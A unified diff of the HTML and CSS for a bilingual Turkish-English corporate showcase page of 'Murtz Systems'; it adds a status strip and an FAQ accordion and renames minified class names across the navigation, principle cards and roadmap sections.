@@ -135,11 +135,63 @@
       font-size: 0.78rem;
       color: rgba(148, 163, 184, 0.75);
     }
+.durum-serit {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.75rem 1.5rem;
+      align-items: center;
+      padding: 0.9rem 1.25rem;
+      margin-bottom: 3rem;
+      border-radius: 14px;
+      border: 1px solid rgba(34, 211, 238, 0.22);
+      background: rgba(8, 15, 28, 0.55);
+      backdrop-filter: blur(12px);
+      font-size: 0.84rem;
+      color: rgba(226, 232, 240, 0.92);
+    }
+    .durum-oge {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.5rem;
+    }
+    .sss-kutu {
+      display: flex;
+      flex-direction: column;
+      gap: 0.75rem;
+      margin-bottom: 2rem;
+    }
+    .sss-oge {
+      border: 1px solid rgba(255, 255, 255, 0.11);
+      border-radius: 14px;
+      background: rgba(15, 23, 42, 0.42);
+      backdrop-filter: blur(10px);
+      padding: 0.95rem 1.25rem;
+      transition: border-color 0.2s ease;
+    }
+    .sss-oge[open] {
+      border-color: rgba(34, 211, 238, 0.42);
+    }
+    .sss-oge summary {
+      cursor: pointer;
+      font-size: 0.95rem;
+      font-weight: 500;
+      color: #f8fafc;
+      list-style: none;
+    }
+    .sss-oge summary::-webkit-details-marker {
+      display: none;
+    }
+    .sss-oge p {
+      margin: 0.75rem 0 0;
+      font-size: 0.88rem;
+      line-height: 1.65;
+      color: rgba(203, 213, 225, 0.88);
+    }
   </style>
 </head>
 <body data-ortam="kozmik">
   
-  <svg class="_m52" aria-hidden="true" focusable="false">
+  <svg class="_m49" aria-hidden="true" focusable="false">
     <defs>
       <symbol id="murtz-lale" viewBox="0 0 922.14117 1028.9196">
         <g transform="translate(-574.34363,-462.20113)">
@@ -157,9 +209,9 @@
 
   
   <div id="uyanis-ekrani" class="uyanis-ekrani" role="status" aria-live="polite">
-    <div class="_m95">
-      <svg class="_m54" aria-hidden="true"><use href="#murtz-lale" /></svg>
-      <p class="_m10" data-tr="Bismillahirrahmanirrahim" data-en="In the name of God, the Most Gracious, the Most Merciful">Bismillahirrahmanirrahim</p>
+    <div class="_m88">
+      <svg class="_m45" aria-hidden="true"><use href="#murtz-lale" /></svg>
+      <p class="_m12" data-tr="Bismillahirrahmanirrahim" data-en="In the name of God, the Most Gracious, the Most Merciful">Bismillahirrahmanirrahim</p>
       <p class="uyanis-dua" data-tr="Başarı yalnızca Allah'tandır. Hamd O'na mahsustur." data-en="Success comes only from Allah. All praise belongs to Him.">Başarı yalnızca Allah'tandır. Hamd O'na mahsustur.</p>
     </div>
   </div>
@@ -167,34 +219,34 @@
   
   <canvas id="biyosfer-tuval" aria-hidden="true"></canvas>
 
-  <div class="_m65" aria-hidden="true">
-    <span class="_m85 _m111"></span>
-    <span class="_m85 _m108"></span>
+  <div class="_m74" aria-hidden="true">
+    <span class="_m95 _m105"></span>
+    <span class="_m95 _m104"></span>
   </div>
   <div class="_m39" aria-hidden="true"></div>
 
   
-  <header class="_m100">
-    <button type="button" class="_m59" id="dugme-ana-don" data-hedef="gorunum-ana" aria-label="Murtz Ana Ekran">
-      <svg class="_m73" aria-hidden="true"><use href="#murtz-yazi-logo" /></svg>
+  <header class="_m92">
+    <button type="button" class="_m62" id="dugme-ana-don" data-hedef="gorunum-ana" aria-label="Murtz Ana Ekran">
+      <svg class="_m76" aria-hidden="true"><use href="#murtz-yazi-logo" /></svg>
     </button>
 
-    <div class="_m44">
-      <nav class="_m29" aria-label="Kurumsal menü">
-        <button type="button" class="_m18" data-hedef="gorunum-kurumsal" data-tr="Kurumsal" data-en="Corporate">Kurumsal</button>
-        <button type="button" class="_m18" data-hedef="gorunum-projeler" data-tr="Faaliyet Alanları" data-en="Focus Areas">Faaliyet Alanları</button>
-        <button type="button" class="_m18" data-hedef="gorunum-mimari" data-tr="Standartlar" data-en="Standards">Standartlar</button>
-        <button type="button" class="_m18" data-hedef="gorunum-lab" data-tr="Ar-Ge Lab" data-en="R&amp;D Lab">Ar-Ge Lab</button>
-        <button type="button" class="_m18" data-hedef="gorunum-iletisim" data-tr="İletişim" data-en="Contact">İletişim</button>
+    <div class="_m38">
+      <nav class="_m25" aria-label="Kurumsal menü">
+        <button type="button" class="_m15" data-hedef="gorunum-kurumsal" data-tr="Kurumsal" data-en="Corporate">Kurumsal</button>
+        <button type="button" class="_m15" data-hedef="gorunum-projeler" data-tr="Faaliyet Alanları" data-en="Focus Areas">Faaliyet Alanları</button>
+        <button type="button" class="_m15" data-hedef="gorunum-mimari" data-tr="Standartlar" data-en="Standards">Standartlar</button>
+        <button type="button" class="_m15" data-hedef="gorunum-lab" data-tr="Ar-Ge Lab" data-en="R&amp;D Lab">Ar-Ge Lab</button>
+        <button type="button" class="_m15" data-hedef="gorunum-iletisim" data-tr="İletişim" data-en="Contact">İletişim</button>
       </nav>
 
-      <div class="_m77" role="group" aria-label="Dil seçimi">
-        <button type="button" class="_m88 aktif" data-dil="tr">TR</button>
-        <span class="_m83" aria-hidden="true">/</span>
-        <button type="button" class="_m88" data-dil="en">EN</button>
+      <div class="_m75" role="group" aria-label="Dil seçimi">
+        <button type="button" class="_m98 aktif" data-dil="tr">TR</button>
+        <span class="_m70" aria-hidden="true">/</span>
+        <button type="button" class="_m98" data-dil="en">EN</button>
       </div>
 
-      <button type="button" class="_m46 _m3" id="dugme-menu-ac" aria-label="Menüyü aç" aria-expanded="false" aria-controls="_m64">
+      <button type="button" class="_m58 _m3" id="dugme-menu-ac" aria-label="Menüyü aç" aria-expanded="false" aria-controls="_m56">
         <svg viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true">
           <line x1="4" y1="8" x2="20" y2="8" />
           <line x1="4" y1="16" x2="20" y2="16" />
@@ -204,13 +256,13 @@
   </header>
 
   
-  <main id="_m15" class="_m15">
+  <main id="_m11" class="_m11">
 
     
     <section id="gorunum-ana" class="_m20 aktif">
-      <div class="_m104">
+      <div class="_m112">
         <article
-          class="_m81 _m109"
+          class="_m78 _m106"
           tabindex="0"
           role="button"
           data-etiket-tr="Teknoloji ve Sistem Mimarisi"
@@ -218,11 +270,11 @@
           data-baslik-tr="Murtz Sistemleri"
           data-baslik-en="Murtz Systems"
         >
-          <div class="_m68">
-            <span class="_m56" aria-hidden="true"></span>
+          <div class="_m66">
+            <span class="_m54" aria-hidden="true"></span>
             <span data-tr="Murtz Sistemleri • Canlı Mimari" data-en="Murtz Systems • Live Architecture">Murtz Sistemleri • Canlı Mimari</span>
           </div>
-          <h1 class="_m78" data-tr="Yerli Akıl.<br>Evrensel Sistem Mimarisi." data-en="Original Mind.<br>Universal System Architecture.">Yerli Akıl.<br>Evrensel Sistem Mimarisi.</h1>
+          <h1 class="_m83" data-tr="Yerli Akıl.<br>Evrensel Sistem Mimarisi." data-en="Original Mind.<br>Universal System Architecture.">Yerli Akıl.<br>Evrensel Sistem Mimarisi.</h1>
           <p class="_m27">
             <span id="daktilo-metin"></span><span class="imlec" aria-hidden="true"></span>
           </p>
@@ -236,87 +288,87 @@
           </div>
         </article>
 
-        <div class="_m40">
-          <div class="_m61">
-            <span class="_m42">0 KB</span>
-            <span class="_m30" data-tr="Harici Kütüphane" data-en="Dependencies">Harici Kütüphane</span>
+        <div class="_m44">
+          <div class="_m57">
+            <span class="_m36">0 KB</span>
+            <span class="_m21" data-tr="Harici Kütüphane" data-en="Dependencies">Harici Kütüphane</span>
           </div>
-          <div class="_m61">
-            <span class="_m42">6</span>
-            <span class="_m30" data-tr="Canlı 3D Sahne" data-en="Live 3D Scenes">Canlı 3D Sahne</span>
+          <div class="_m57">
+            <span class="_m36">6</span>
+            <span class="_m21" data-tr="Canlı 3D Sahne" data-en="Live 3D Scenes">Canlı 3D Sahne</span>
           </div>
-          <div class="_m61">
-            <span class="_m42">TR/EN</span>
-            <span class="_m30" data-tr="Küresel Vitrin" data-en="Global Ready">Küresel Vitrin</span>
+          <div class="_m57">
+            <span class="_m36">TR/EN</span>
+            <span class="_m21" data-tr="Küresel Vitrin" data-en="Global Ready">Küresel Vitrin</span>
           </div>
-          <div class="_m61">
-            <span class="_m42">2026</span>
-            <span class="_m30" data-tr="Yeni Nesil" data-en="Next Gen">Yeni Nesil</span>
+          <div class="_m57">
+            <span class="_m36">2026</span>
+            <span class="_m21" data-tr="Yeni Nesil" data-en="Next Gen">Yeni Nesil</span>
           </div>
         </div>
 
         <div class="_m41">
-          <button type="button" class="_m58 _m90" data-hedef="gorunum-lab" data-tr="Simülasyon &amp; Lab'ı Aç" data-en="Open Simulation &amp; Lab">Simülasyon &amp; Lab'ı Aç</button>
-          <button type="button" class="_m58" data-hedef="gorunum-simulasyon" data-tr="3D Sahne Kontrolleri" data-en="3D Scene Controls">3D Sahne Kontrolleri</button>
+          <button type="button" class="_m63 _m101" data-hedef="gorunum-lab" data-tr="Simülasyon &amp; Lab'ı Aç" data-en="Open Simulation &amp; Lab">Simülasyon &amp; Lab'ı Aç</button>
+          <button type="button" class="_m63" data-hedef="gorunum-simulasyon" data-tr="3D Sahne Kontrolleri" data-en="3D Scene Controls">3D Sahne Kontrolleri</button>
         </div>
       </div>
 
       
-      <div class="_m55">
-        <article class="_m81" tabindex="0" role="button" data-etiket-tr="01 / İlke" data-etiket-en="01 / Principle" data-baslik-tr="Ağır Yüklerden Arındırılmış Çekirdek" data-baslik-en="A Core Freed from Heavy Weight">
+      <div class="_m47">
+        <article class="_m78" tabindex="0" role="button" data-etiket-tr="01 / İlke" data-etiket-en="01 / Principle" data-baslik-tr="Ağır Yüklerden Arındırılmış Çekirdek" data-baslik-en="A Core Freed from Heavy Weight">
           <span class="_m116">01</span>
-          <h2 class="_m80" data-tr="Ağır yüklerden arındırılmış çekirdek." data-en="A core freed from heavy weight.">Ağır yüklerden arındırılmış çekirdek.</h2>
-          <p class="_m94" data-tr="Hazır çerçeveler yerine saf matematik ve yalın mühendislik disiplini." data-en="Pure mathematics and lean engineering discipline instead of bloated frameworks.">Hazır çerçeveler yerine saf matematik ve yalın mühendislik disiplini.</p>
+          <h2 class="_m73" data-tr="Ağır yüklerden arındırılmış çekirdek." data-en="A core freed from heavy weight.">Ağır yüklerden arındırılmış çekirdek.</h2>
+          <p class="_m100" data-tr="Hazır çerçeveler yerine saf matematik ve yalın mühendislik disiplini." data-en="Pure mathematics and lean engineering discipline instead of bloated frameworks.">Hazır çerçeveler yerine saf matematik ve yalın mühendislik disiplini.</p>
           <div class="tam-icerik" hidden>
             <div class="tam-tr"><p>Murtz mümkün olan en yalın, en hızlı ve en anlaşılır çekirdek mimariyi savunur.</p></div>
             <div class="tam-en"><p>Murtz favors the leanest, fastest and clearest core architecture possible.</p></div>
           </div>
         </article>
 
-        <article class="_m81" tabindex="0" role="button" data-etiket-tr="02 / Ufuk" data-etiket-en="02 / Horizon" data-baslik-tr="Tek Bir Projeye Sığmayan Çatı" data-baslik-en="An Umbrella Beyond Any Single Project">
+        <article class="_m78" tabindex="0" role="button" data-etiket-tr="02 / Ufuk" data-etiket-en="02 / Horizon" data-baslik-tr="Tek Bir Projeye Sığmayan Çatı" data-baslik-en="An Umbrella Beyond Any Single Project">
           <span class="_m116">02</span>
-          <h2 class="_m80" data-tr="Tek bir projeye sığmayan teknoloji çatısı." data-en="A technology umbrella beyond one project.">Tek bir projeye sığmayan teknoloji çatısı.</h2>
-          <p class="_m94" data-tr="Yazılım, sistem tasarımı ve yeni inovasyonlar için büyüyen ekosistem." data-en="A growing ecosystem for software, systems design and future innovations.">Yazılım, sistem tasarımı ve yeni inovasyonlar için büyüyen ekosistem.</p>
+          <h2 class="_m73" data-tr="Tek bir projeye sığmayan teknoloji çatısı." data-en="A technology umbrella beyond one project.">Tek bir projeye sığmayan teknoloji çatısı.</h2>
+          <p class="_m100" data-tr="Yazılım, sistem tasarımı ve yeni inovasyonlar için büyüyen ekosistem." data-en="A growing ecosystem for software, systems design and future innovations.">Yazılım, sistem tasarımı ve yeni inovasyonlar için büyüyen ekosistem.</p>
           <div class="tam-icerik" hidden>
             <div class="tam-tr"><p>Murtz gelecekte hayat bulacak farklı mühendislik projelerinin ortak çatısıdır.</p></div>
             <div class="tam-en"><p>Murtz is a shared roof for multi-disciplinary engineering initiatives built over time.</p></div>
           </div>
         </article>
 
-        <article class="_m81" tabindex="0" role="button" data-etiket-tr="03 / Ruh" data-etiket-en="03 / Spirit" data-baslik-tr="Yerli Akıl, Evrensel Standart" data-baslik-en="Local Mind, Universal Standard">
+        <article class="_m78" tabindex="0" role="button" data-etiket-tr="03 / Ruh" data-etiket-en="03 / Spirit" data-baslik-tr="Yerli Akıl, Evrensel Standart" data-baslik-en="Local Mind, Universal Standard">
           <span class="_m116">03</span>
-          <h2 class="_m80" data-tr="Yerli akıl, evrensel mühendislik standardı." data-en="Original local mind, universal standard.">Yerli akıl, evrensel mühendislik standardı.</h2>
-          <p class="_m94" data-tr="Köklerinden beslenen, dünyayla yarışabilen özgün sistem dili." data-en="An original systems language rooted in identity and built for global caliber.">Köklerinden beslenen, dünyayla yarışabilen özgün sistem dili.</p>
+          <h2 class="_m73" data-tr="Yerli akıl, evrensel mühendislik standardı." data-en="Original local mind, universal standard.">Yerli akıl, evrensel mühendislik standardı.</h2>
+          <p class="_m100" data-tr="Köklerinden beslenen, dünyayla yarışabilen özgün sistem dili." data-en="An original systems language rooted in identity and built for global caliber.">Köklerinden beslenen, dünyayla yarışabilen özgün sistem dili.</p>
           <div class="tam-icerik" hidden>
             <div class="tam-tr"><p>Kendi tasarım dilini kurmak ve lale sembolünü çağdaş mühendislikle buluşturmak Murtz'un karakteridir.</p></div>
             <div class="tam-en"><p>Uniting the timeless tulip emblem with contemporary systems engineering defines Murtz's character.</p></div>
           </div>
         </article>
 
-        <article class="_m81" tabindex="0" role="button" data-etiket-tr="04 / Denge" data-etiket-en="04 / Balance" data-baslik-tr="Sükûnet ve Yüksek Verimlilik" data-baslik-en="Calmness and High Efficiency">
+        <article class="_m78" tabindex="0" role="button" data-etiket-tr="04 / Denge" data-etiket-en="04 / Balance" data-baslik-tr="Sükûnet ve Yüksek Verimlilik" data-baslik-en="Calmness and High Efficiency">
           <span class="_m116">04</span>
-          <h2 class="_m80" data-tr="Görsel sükûnet, yüksek hesaplama verimi." data-en="Visual calm, high computational efficiency.">Görsel sükûnet, yüksek hesaplama verimi.</h2>
-          <p class="_m94" data-tr="Gürültüsüz, keskin ve cihaz dostu akışkan arayüz." data-en="Quiet, sharp and device-friendly fluid interface.">Gürültüsüz, keskin ve cihaz dostu akışkan arayüz.</p>
+          <h2 class="_m73" data-tr="Görsel sükûnet, yüksek hesaplama verimi." data-en="Visual calm, high computational efficiency.">Görsel sükûnet, yüksek hesaplama verimi.</h2>
+          <p class="_m100" data-tr="Gürültüsüz, keskin ve cihaz dostu akışkan arayüz." data-en="Quiet, sharp and device-friendly fluid interface.">Gürültüsüz, keskin ve cihaz dostu akışkan arayüz.</p>
           <div class="tam-icerik" hidden>
             <div class="tam-tr"><p>Her piksel ve her işlemci döngüsü ölçülü kullanılır; cihazı yormaz.</p></div>
             <div class="tam-en"><p>Every pixel and CPU cycle is spent with restraint to conserve battery.</p></div>
           </div>
         </article>
 
-        <article class="_m81" tabindex="0" role="button" data-etiket-tr="05 / Niyet" data-etiket-en="05 / Intention" data-baslik-tr="Hamd, Şükür ve Samimi Gayret" data-baslik-en="Gratitude and Sincere Effort">
+        <article class="_m78" tabindex="0" role="button" data-etiket-tr="05 / Niyet" data-etiket-en="05 / Intention" data-baslik-tr="Hamd, Şükür ve Samimi Gayret" data-baslik-en="Gratitude and Sincere Effort">
           <span class="_m116">05</span>
-          <h2 class="_m80" data-tr="Bismillah ile başlar, şükür ile olgunlaşır." data-en="Begins with gratitude, matures through effort.">Bismillah ile başlar, şükür ile olgunlaşır.</h2>
-          <p class="_m94" data-tr="Gayret bizden, bereket ve tevfik âlemlerin Rabb'indendir." data-en="Effort is ours; blessing and guidance belong to God.">Gayret bizden, bereket ve tevfik âlemlerin Rabb'indendir.</p>
+          <h2 class="_m73" data-tr="Bismillah ile başlar, şükür ile olgunlaşır." data-en="Begins with gratitude, matures through effort.">Bismillah ile başlar, şükür ile olgunlaşır.</h2>
+          <p class="_m100" data-tr="Gayret bizden, bereket ve tevfik âlemlerin Rabb'indendir." data-en="Effort is ours; blessing and guidance belong to God.">Gayret bizden, bereket ve tevfik âlemlerin Rabb'indendir.</p>
           <div class="tam-icerik" hidden>
             <div class="tam-tr"><p>Bu yolda atılan her adım; dürüstlük, sabır, merak ve şükür niyetiyle atılır.</p></div>
             <div class="tam-en"><p>Every step is taken with sincerity, patience, curiosity and gratitude.</p></div>
           </div>
         </article>
 
-        <article class="_m81" tabindex="0" role="button" data-etiket-tr="06 / Erişim" data-etiket-en="06 / Access" data-baslik-tr="Doğrudan Kurumsal İletişim" data-baslik-en="Direct Corporate Contact">
+        <article class="_m78" tabindex="0" role="button" data-etiket-tr="06 / Erişim" data-etiket-en="06 / Access" data-baslik-tr="Doğrudan Kurumsal İletişim" data-baslik-en="Direct Corporate Contact">
           <span class="_m116">06</span>
-          <h2 class="_m80" data-tr="Doğrudan kurumsal iletişim ve iş birliği." data-en="Direct corporate contact and collaboration.">Doğrudan kurumsal iletişim ve iş birliği.</h2>
-          <p class="_m94" data-tr="Ar-Ge, mühendislik ve proje değerlendirmeleri için bize ulaşın." data-en="Reach out for R&amp;D, engineering and project inquiries.">Ar-Ge, mühendislik ve proje değerlendirmeleri için bize ulaşın.</p>
+          <h2 class="_m73" data-tr="Doğrudan kurumsal iletişim ve iş birliği." data-en="Direct corporate contact and collaboration.">Doğrudan kurumsal iletişim ve iş birliği.</h2>
+          <p class="_m100" data-tr="Ar-Ge, mühendislik ve proje değerlendirmeleri için bize ulaşın." data-en="Reach out for R&amp;D, engineering and project inquiries.">Ar-Ge, mühendislik ve proje değerlendirmeleri için bize ulaşın.</p>
           <div class="tam-icerik" hidden>
             <div class="tam-tr"><p>Kurumsal iletişim için <strong>info@murtz.com.tr</strong> adresinden ulaşabilirsiniz.</p></div>
             <div class="tam-en"><p>Reach us directly at <strong>info@murtz.com.tr</strong>.</p></div>
@@ -326,7 +378,7 @@
 
       
       <section class="ana-alt-bolum">
-        <p class="_m71" data-tr="TEKNOLOJİ YIĞINI" data-en="TECH STACK">TEKNOLOJİ YIĞINI</p>
+        <p class="_m82" data-tr="TEKNOLOJİ YIĞINI" data-en="TECH STACK">TEKNOLOJİ YIĞINI</p>
         <h2 class="ana-alt-baslik" data-tr="Altyapı ve Mühendislik Araçları" data-en="Infrastructure &amp; Engineering Stack">Altyapı ve Mühendislik Araçları</h2>
         <div class="teknoloji-yigin">
           <span class="tek-rozet">C / C++</span>
@@ -340,60 +392,95 @@
           <span class="tek-rozet">Web Audio API</span>
         </div>
 
-        <p class="_m71" data-tr="YOL HARİTASI" data-en="ROADMAP">YOL HARİTASI</p>
+        <p class="_m82" data-tr="YOL HARİTASI" data-en="ROADMAP">YOL HARİTASI</p>
         <h2 class="ana-alt-baslik" data-tr="Gelişim Kilometre Taşları" data-en="Development Milestones">Gelişim Kilometre Taşları</h2>
-        <div class="_m55">
-          <article class="_m81" tabindex="0">
+        <div class="_m47">
+          <article class="_m78" tabindex="0">
             <span class="_m116">2026 Q4</span>
-            <h3 class="_m80" data-tr="Çekirdek Kimlik ve Canlı Vitrin" data-en="Core Identity &amp; Live Showcase">Çekirdek Kimlik ve Canlı Vitrin</h3>
-            <p class="_m94" data-tr="murtz.com.tr alan adı, 3D motor ve tarayıcı içi mühendislik laboratuvarı yayında." data-en="murtz.com.tr domain, 3D engine and browser engineering lab launched.">murtz.com.tr alan adı, 3D motor ve tarayıcı içi mühendislik laboratuvarı yayında.</p>
+            <h3 class="_m73" data-tr="Çekirdek Kimlik ve Canlı Vitrin" data-en="Core Identity &amp; Live Showcase">Çekirdek Kimlik ve Canlı Vitrin</h3>
+            <p class="_m100" data-tr="murtz.com.tr alan adı, 3D motor ve tarayıcı içi mühendislik laboratuvarı yayında." data-en="murtz.com.tr domain, 3D engine and browser engineering lab launched.">murtz.com.tr alan adı, 3D motor ve tarayıcı içi mühendislik laboratuvarı yayında.</p>
           </article>
-          <article class="_m81" tabindex="0">
+          <article class="_m78" tabindex="0">
             <span class="_m116">2027 Q1</span>
-            <h3 class="_m80" data-tr="Gömülü Sistem Prototipleri" data-en="Embedded System Prototypes">Gömülü Sistem Prototipleri</h3>
-            <p class="_m94" data-tr="Donanım-yazılım bütünleşik kontrol ve haberleşme modüllerinin saha testleri." data-en="Field tests for integrated hardware-software control and communication modules.">Donanım-yazılım bütünleşik kontrol ve haberleşme modüllerinin saha testleri.</p>
+            <h3 class="_m73" data-tr="Gömülü Sistem Prototipleri" data-en="Embedded System Prototypes">Gömülü Sistem Prototipleri</h3>
+            <p class="_m100" data-tr="Donanım-yazılım bütünleşik kontrol ve haberleşme modüllerinin saha testleri." data-en="Field tests for integrated hardware-software control and communication modules.">Donanım-yazılım bütünleşik kontrol ve haberleşme modüllerinin saha testleri.</p>
           </article>
-          <article class="_m81" tabindex="0">
+          <article class="_m78" tabindex="0">
             <span class="_m116">2027 Q2+</span>
-            <h3 class="_m80" data-tr="Ekosistem Genişlemesi" data-en="Ecosystem Expansion">Ekosistem Genişlemesi</h3>
-            <p class="_m94" data-tr="Yeni Ar-Ge başlıklarının ve açık teknik yayınların kademeli paylaşımı." data-en="Gradual release of new R&amp;D tracks and open technical publications.">Yeni Ar-Ge başlıklarının ve açık teknik yayınların kademeli paylaşımı.</p>
+            <h3 class="_m73" data-tr="Ekosistem Genişlemesi" data-en="Ecosystem Expansion">Ekosistem Genişlemesi</h3>
+            <p class="_m100" data-tr="Yeni Ar-Ge başlıklarının ve açık teknik yayınların kademeli paylaşımı." data-en="Gradual release of new R&amp;D tracks and open technical publications.">Yeni Ar-Ge başlıklarının ve açık teknik yayınların kademeli paylaşımı.</p>
           </article>
+        </div>
+      </section>
+
+      <section class="ana-alt-bolum">
+        <div class="durum-serit">
+          <span class="durum-oge"><span class="_m54" aria-hidden="true"></span> <span data-tr="Motor: Aktif" data-en="Engine: Active">Motor: Aktif</span></span>
+          <span class="durum-oge" data-tr="Gecikme: 0 ms" data-en="Latency: 0 ms">Gecikme: 0 ms</span>
+          <span class="durum-oge" data-tr="Sahne: 6/6 Hazır" data-en="Scenes: 6/6 Ready">Sahne: 6/6 Hazır</span>
+          <span class="durum-oge" data-tr="Bağımlılık: 0 KB" data-en="Dependencies: 0 KB">Bağımlılık: 0 KB</span>
+        </div>
+
+        
+        <p class="_m82" data-tr="MERAK EDİLENLER" data-en="FAQ">MERAK EDİLENLER</p>
+        <h2 class="ana-alt-baslik" data-tr="Sıkça Sorulan Sorular" data-en="Frequently Asked Questions">Sıkça Sorulan Sorular</h2>
+
+        <div class="sss-kutu">
+          <details class="sss-oge">
+            <summary data-tr="Murtz nedir ve hangi alanlarda çalışır?" data-en="What is Murtz and what are its focus areas?">Murtz nedir ve hangi alanlarda çalışır?</summary>
+            <p data-tr="Murtz; yazılım, gömülü sistemler, donanım-yazılım bütünleşik mimari ve özgün mühendislik çözümleri geliştiren bağımsız bir teknoloji kuruluşudur." data-en="Murtz is an independent technology establishment developing software, embedded systems and lean engineering architectures.">Murtz; yazılım, gömülü sistemler, donanım-yazılım bütünleşik mimari ve özgün mühendislik çözümleri geliştiren bağımsız bir teknoloji kuruluşudur.</p>
+          </details>
+
+          <details class="sss-oge">
+            <summary data-tr="Bu web sitesi neden harici kütüphane kullanmıyor?" data-en="Why does this website use zero external libraries?">Bu web sitesi neden harici kütüphane kullanmıyor?</summary>
+            <p data-tr="Sıfır bağımlılık ilkemiz gereği tüm 3D sahneler, geçişler ve laboratuvar araçları doğrudan saf HTML, CSS ve JavaScript ile sıfır ek yükle çalışır." data-en="Following our zero-dependency principle, all 3D scenes and lab tools run in pure HTML, CSS and JavaScript.">Sıfır bağımlılık ilkemiz gereği tüm 3D sahneler, geçişler ve laboratuvar araçları doğrudan saf HTML, CSS ve JavaScript ile sıfır ek yükle çalışır.</p>
+          </details>
+
+          <details class="sss-oge">
+            <summary data-tr="Ar-Ge Laboratuvarı'ndaki araçlar verilerimi sunucuya gönderiyor mu?" data-en="Do the Lab tools send my files to any server?">Ar-Ge Laboratuvarı'ndaki araçlar verilerimi sunucuya gönderiyor mu?</summary>
+            <p data-tr="Hayır. Binary / Vector Table analizörü dahil tüm araçlar tamamen tarayıcı içinde (air-gapped / client-side) çalışır; hiçbir dosya dışarı çıkmaz." data-en="No. All tools, including the binary inspector, run strictly client-side in your browser.">Hayır. Binary / Vector Table analizörü dahil tüm araçlar tamamen tarayıcı içinde (air-gapped / client-side) çalışır; hiçbir dosya dışarı çıkmaz.</p>
+          </details>
+
+          <details class="sss-oge">
+            <summary data-tr="İş birliği veya teknik iletişim için nasıl ulaşabilirim?" data-en="How can I reach out for collaboration or inquiries?">İş birliği veya teknik iletişim için nasıl ulaşabilirim?</summary>
+            <p data-tr="Kurumsal e-posta adresimiz info@murtz.com.tr üzerinden veya @murtzsystems resmî hesaplarımızdan doğrudan iletişime geçebilirsiniz." data-en="You can contact us directly at info@murtz.com.tr or via @murtzsystems official channels.">Kurumsal e-posta adresimiz info@murtz.com.tr üzerinden veya @murtzsystems resmî hesaplarımızdan doğrudan iletişime geçebilirsiniz.</p>
+          </details>
         </div>
       </section>
     </section>
 
     
     <section id="gorunum-kurumsal" class="_m20">
-      <div class="_m14">
-        <button type="button" class="_m66" data-hedef="gorunum-ana">
+      <div class="_m9">
+        <button type="button" class="_m69" data-hedef="gorunum-ana">
           <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Geri" data-en="Back">Geri</span>
         </button>
-        <p class="_m71" data-tr="01 / Kurumsal" data-en="01 / Corporate">01 / Kurumsal</p>
-        <h2 class="_m32" data-tr="Kuruluş Kimliği" data-en="Corporate Identity">Kuruluş Kimliği</h2>
-        <div class="_m76">
-          <article id="oge-hakkimizda" class="_m81" tabindex="0" role="button" data-etiket-tr="01.1 / Hakkımızda" data-etiket-en="01.1 / About" data-baslik-tr="Hakkımızda" data-baslik-en="About Us">
+        <p class="_m82" data-tr="01 / Kurumsal" data-en="01 / Corporate">01 / Kurumsal</p>
+        <h2 class="_m42" data-tr="Kuruluş Kimliği" data-en="Corporate Identity">Kuruluş Kimliği</h2>
+        <div class="_m80">
+          <article id="oge-hakkimizda" class="_m78" tabindex="0" role="button" data-etiket-tr="01.1 / Hakkımızda" data-etiket-en="01.1 / About" data-baslik-tr="Hakkımızda" data-baslik-en="About Us">
             <span class="_m116">01.1</span>
-            <h3 class="_m80" data-tr="Hakkımızda" data-en="About Us">Hakkımızda</h3>
-            <p class="_m94" data-tr="Bağımsız teknoloji ve sistem mühendisliği girişimi." data-en="Independent technology and systems engineering initiative.">Bağımsız teknoloji ve sistem mühendisliği girişimi.</p>
+            <h3 class="_m73" data-tr="Hakkımızda" data-en="About Us">Hakkımızda</h3>
+            <p class="_m100" data-tr="Bağımsız teknoloji ve sistem mühendisliği girişimi." data-en="Independent technology and systems engineering initiative.">Bağımsız teknoloji ve sistem mühendisliği girişimi.</p>
             <div class="tam-icerik" hidden>
               <div class="tam-tr"><p>Murtz; karmaşık yazılım ve donanım süreçlerini yalın, hafif ve sürdürülebilir bir mimariye dönüştürmek amacıyla kurulan bağımsız bir teknoloji ve sistem mühendisliği girişimidir.</p></div>
               <div class="tam-en"><p>Murtz is an independent technology and systems engineering initiative turning complex processes into lean, sustainable architectures.</p></div>
             </div>
           </article>
-          <article id="oge-misyon" class="_m81" tabindex="0" role="button" data-etiket-tr="01.2 / Misyon" data-etiket-en="01.2 / Mission" data-baslik-tr="Misyon" data-baslik-en="Mission">
+          <article id="oge-misyon" class="_m78" tabindex="0" role="button" data-etiket-tr="01.2 / Misyon" data-etiket-en="01.2 / Mission" data-baslik-tr="Misyon" data-baslik-en="Mission">
             <span class="_m116">01.2</span>
-            <h3 class="_m80" data-tr="Misyon" data-en="Mission">Misyon</h3>
-            <p class="_m94" data-tr="Dışa bağımlılığı azaltan, yüksek verimli özgün sistemler." data-en="High-efficiency original systems reducing external dependency.">Dışa bağımlılığı azaltan, yüksek verimli özgün sistemler.</p>
+            <h3 class="_m73" data-tr="Misyon" data-en="Mission">Misyon</h3>
+            <p class="_m100" data-tr="Dışa bağımlılığı azaltan, yüksek verimli özgün sistemler." data-en="High-efficiency original systems reducing external dependency.">Dışa bağımlılığı azaltan, yüksek verimli özgün sistemler.</p>
             <div class="tam-icerik" hidden>
               <div class="tam-tr"><p>Dışa bağımlılığı en aza indiren, yüksek verimli ve özgün mühendislik sistemleri tasarlayarak geleceğin altyapılarına sağlam bir temel oluşturmak.</p></div>
               <div class="tam-en"><p>To build reliable foundations for future infrastructures with minimal external dependency.</p></div>
             </div>
           </article>
-          <article id="oge-vizyon" class="_m81" tabindex="0" role="button" data-etiket-tr="01.3 / Vizyon" data-etiket-en="01.3 / Vision" data-baslik-tr="Vizyon" data-baslik-en="Vision">
+          <article id="oge-vizyon" class="_m78" tabindex="0" role="button" data-etiket-tr="01.3 / Vizyon" data-etiket-en="01.3 / Vision" data-baslik-tr="Vizyon" data-baslik-en="Vision">
             <span class="_m116">01.3</span>
-            <h3 class="_m80" data-tr="Vizyon" data-en="Vision">Vizyon</h3>
